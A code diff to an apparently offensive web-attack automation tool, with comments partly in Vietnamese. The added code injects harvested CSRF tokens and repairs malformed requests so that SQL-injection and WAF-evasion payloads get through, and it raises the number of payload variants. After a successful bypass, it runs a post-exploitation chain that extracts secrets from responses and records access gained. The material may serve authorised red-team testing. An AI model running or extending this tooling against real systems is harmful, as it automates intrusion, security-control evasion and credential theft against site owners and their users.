@@ -38,9 +38,11 @@ _ATTACK_LAB_DIR = Path(__file__).resolve().parent
 if str(_ATTACK_LAB_DIR) not in sys.path:
     sys.path.insert(0, str(_ATTACK_LAB_DIR))
 
+from agent.chain import run_post_exploitation  # noqa: E402
 from agent.crawler import Crawler, merge_endpoint_dicts  # noqa: E402
 from agent.evasion import EvasionEngine, suggest_chain  # noqa: E402
 from agent.exploits import LogicExploitEngine  # noqa: E402
+from agent.feedback import extract_csrf_token, extract_secrets, is_csrf_failure, repair_extra_fields  # noqa: E402
 from agent.oob import (  # noqa: E402
     DELAY_PAYLOADS,
     DNSCallbackServer,
@@ -55,6 +57,7 @@ from agent.store import RunStore  # noqa: E402
 from agent.synthesizer import FALLBACK_TEST_CASES, OpenAPIPayloadSynthesizer  # noqa: E402
 from agent.tools import (  # noqa: E402
     AuthSession,
+    HttpDispatcher,
     build_request_parts,
     confirm_exploitation,
     is_gateway_block_response,
@@ -393,7 +396,7 @@ def _build_http_request_parts(
     return build_request_parts(case, payload_value, base_url=base_url, technique=technique)
 
 
-def _synthesize_cases(target_url: str, spec_url: str | None, campaign: str, payload_variants: int = 1, crawl: bool = False, auth: AuthSession | None = None, login_cookies: Any = None) -> tuple[dict[str, Any], list[dict[str, Any]]]:
+def _synthesize_cases(target_url: str, spec_url: str | None, campaign: str, payload_variants: int = 3, crawl: bool = False, auth: AuthSession | None = None, login_cookies: Any = None) -> tuple[dict[str, Any], list[dict[str, Any]]]:
     """Run Red Team OpenAPI recon, falling back to passive HTML/JS crawl when Swagger is hidden."""
     agent = APIReconAgent(
         target_base_url=target_url,
@@ -842,7 +845,7 @@ async def attack_stream(
         oob = bool(p.get("oob", False))
         oob_dns_domain = p.get("oob_dns_domain")
         oob_dns_port = int(p.get("oob_dns_port", 53))
-        payload_variants = int(p.get("payload_variants", 1))
+        payload_variants = int(p.get("payload_variants", 3))
         crawl = bool(p.get("crawl", False))
         retries = int(p.get("retries", 1))
         concurrency = int(p.get("concurrency", 1))
@@ -1034,6 +1037,14 @@ async def attack_stream(
                 cap nhat truc tiep (moi phep += la mot bieu thuc sync nen
                 an toan trong asyncio).
                 """
+                # Bản sao mutable: vòng phản hồi lỗi vá extra_fields tại chỗ
+                # (field thiếu, CSRF token) như runner CLI.
+                case = dict(case)
+                case["extra_fields"] = dict(case.get("extra_fields") or {})
+                repairs_left = 3
+                csrf_retried = False
+                skip_mutation = False
+                last_body_text = ""
                 family = str(case.get("family") or "SQL_INJECTION")
                 baseline_payload = str(case.get("baseline_payload") or "")
                 request_type = str(case.get("request_type") or "query")
@@ -1058,6 +1069,21 @@ async def attack_stream(
                             hdrs[str(hk)] = str(hv)
                     return _with_auth(hdrs)
 
+                # CSRF chủ động: form POST trên web thật cần hidden token.
+                if (
+                    request_type == "form"
+                    and str(case.get("method") or "GET").upper() in ("POST", "PUT", "PATCH")
+                    and not any(k.lower() in ("csrfmiddlewaretoken", "_csrf", "csrf_token") for k in case["extra_fields"])
+                ):
+                    try:
+                        _csrf_url = target.rstrip("/") + "/" + str(case.get("endpoint") or "/").lstrip("/")
+                        _csrf_resp = await client.request("GET", _csrf_url, headers=_build_case_headers())
+                        _csrf_field = extract_csrf_token(_csrf_resp.text or "")
+                        if _csrf_field:
+                            case["extra_fields"][_csrf_field[0]] = _csrf_field[1]
+                    except Exception:
+                        pass
+
                 # Benign baseline check (Differential Verification) before security probes
                 benign_val = "1" if request_type == "path" else "clean_baseline_probe"
                 b_method, b_url, b_params, b_json, b_form, b_files, b_content, b_theaders = _build_http_request_parts(target, case, benign_val)
@@ -1079,7 +1105,8 @@ async def attack_stream(
                 last_status_code = baseline_obs["status_code"] or 403
                 last_waf_score = 0.0
 
-                for attempt in range(1, effective_attempts + 1):
+                attempt = 1
+                while attempt <= effective_attempts:
                     round_counter[0] += 1
                     # Chụp số round ngay sau khi tăng: các task song song
                     # (concurrency > 1) cùng tăng round_counter rồi mới đọc
@@ -1090,7 +1117,9 @@ async def attack_stream(
                     q_ranking: list[dict[str, Any]] = []
 
                     # Choose mutation after an initial block when strategy != static
-                    if attempt > 1:
+                    # (bỏ qua khi vòng trước vừa vá lỗi 400/422/CSRF: thử lại
+                    # cùng payload với request đã hợp lệ).
+                    if attempt > 1 and not skip_mutation:
                         avail_techs = _EVASION_ENGINE.get_available_techniques(family)
                         unused_techs = [t for t in avail_techs if t not in used_techs]
                         selected_tech: str | None = None
@@ -1262,15 +1291,84 @@ async def attack_stream(
                         "summary": {},
                     }
                     yield ("probe", probe_event)
+                    last_body_text = body_text
 
                     if verdict in ("EXPLOITED", "BYPASSED_REDACTED", "PASSED_WAF") or status_code == 0 or status_code in (404, 405, 429):
                         break
+
+                    # Vòng phản hồi lỗi (như runner CLI): 400/422 = request
+                    # chưa hợp lệ, đọc lỗi vá field rồi thử lại cùng payload,
+                    # không tính vào vòng né WAF.
+                    if status_code in (400, 422) and repairs_left > 0:
+                        _new_fields, _repaired = repair_extra_fields(
+                            case["extra_fields"], body_text,
+                            exclude_field=str(case.get("param_name") or ""),
+                        )
+                        if _repaired:
+                            repairs_left -= 1
+                            case["extra_fields"] = _new_fields
+                            current_tech = f"error_repair:{','.join(_repaired)}"
+                            skip_mutation = True
+                            continue
+                    # 403 do CSRF của app đích: lấy token rồi thử lại 1 lần.
+                    if not csrf_retried and is_csrf_failure(status_code, body_text):
+                        csrf_retried = True
+                        try:
+                            _csrf_url = target.rstrip("/") + "/" + str(case.get("endpoint") or "/").lstrip("/")
+                            _csrf_resp = await client.request("GET", _csrf_url, headers=_build_case_headers())
+                            _csrf_field = extract_csrf_token(_csrf_resp.text or "")
+                        except Exception:
+                            _csrf_field = None
+                        if _csrf_field:
+                            case["extra_fields"][_csrf_field[0]] = _csrf_field[1]
+                            current_tech = f"csrf_token_injected:{_csrf_field[0]}"
+                            skip_mutation = True
+                            continue
+                    skip_mutation = False
+                    attempt += 1
 
                 # Kiểm chứng mù / ngoại băng sau vòng đột biến chính của case
                 # (chỉ khi case chưa bypass — để xác nhận lỗ hổng mà response
                 # không thể hiện trực tiếp).
                 case_bypassed = verdict in ("EXPLOITED", "BYPASSED_REDACTED", "PASSED_WAF")
                 endpoint_reachable = last_status_code not in (0, 404, 405)
+
+                # Nối chuỗi sau khai thác (như runner CLI): token chaining,
+                # dò ngữ cảnh SQLi, đào sâu CMD — chạy sync trong thread
+                # riêng qua HttpDispatcher cùng target/auth.
+                if case_bypassed:
+                    try:
+                        _proxy_prefix = "/api/proxy" if ":8000" in target else ""
+                        _sync_dispatcher = HttpDispatcher(
+                            base_url=target, proxy_prefix=_proxy_prefix,
+                            timeout=6.0, auth=auth_session,
+                        )
+                        _chain_result = {
+                            "endpoint": case.get("endpoint"),
+                            "method": str(case.get("method") or "GET").upper(),
+                            "family": family,
+                            "target_param": case.get("param_name"),
+                            "success": True,
+                            "exploitation_confirmed": verdict == "EXPLOITED",
+                            "harvested_secrets": extract_secrets(last_body_text),
+                            "final_extra_fields": dict(case["extra_fields"]),
+                        }
+                        try:
+                            _post_report = await asyncio.to_thread(
+                                run_post_exploitation, _sync_dispatcher, [case], [_chain_result]
+                            )
+                        finally:
+                            _sync_dispatcher.close()
+                        if _post_report.get("steps"):
+                            yield ("post_exploit", {
+                                "case_index": idx_case + 1,
+                                "endpoint": case.get("endpoint"),
+                                "family": family,
+                                "steps": _post_report["steps"],
+                                "access_gained": _post_report.get("access_gained", []),
+                            })
+                    except Exception as exc:
+                        logger.debug("Post-exploitation failed for case %s: %s", idx_case + 1, exc)
                 if blind and not case_bypassed and endpoint_reachable and family.upper() == "SQL_INJECTION":
                     try:
                         benign_payload = "1" if request_type == "path" else "clean_baseline_probe"
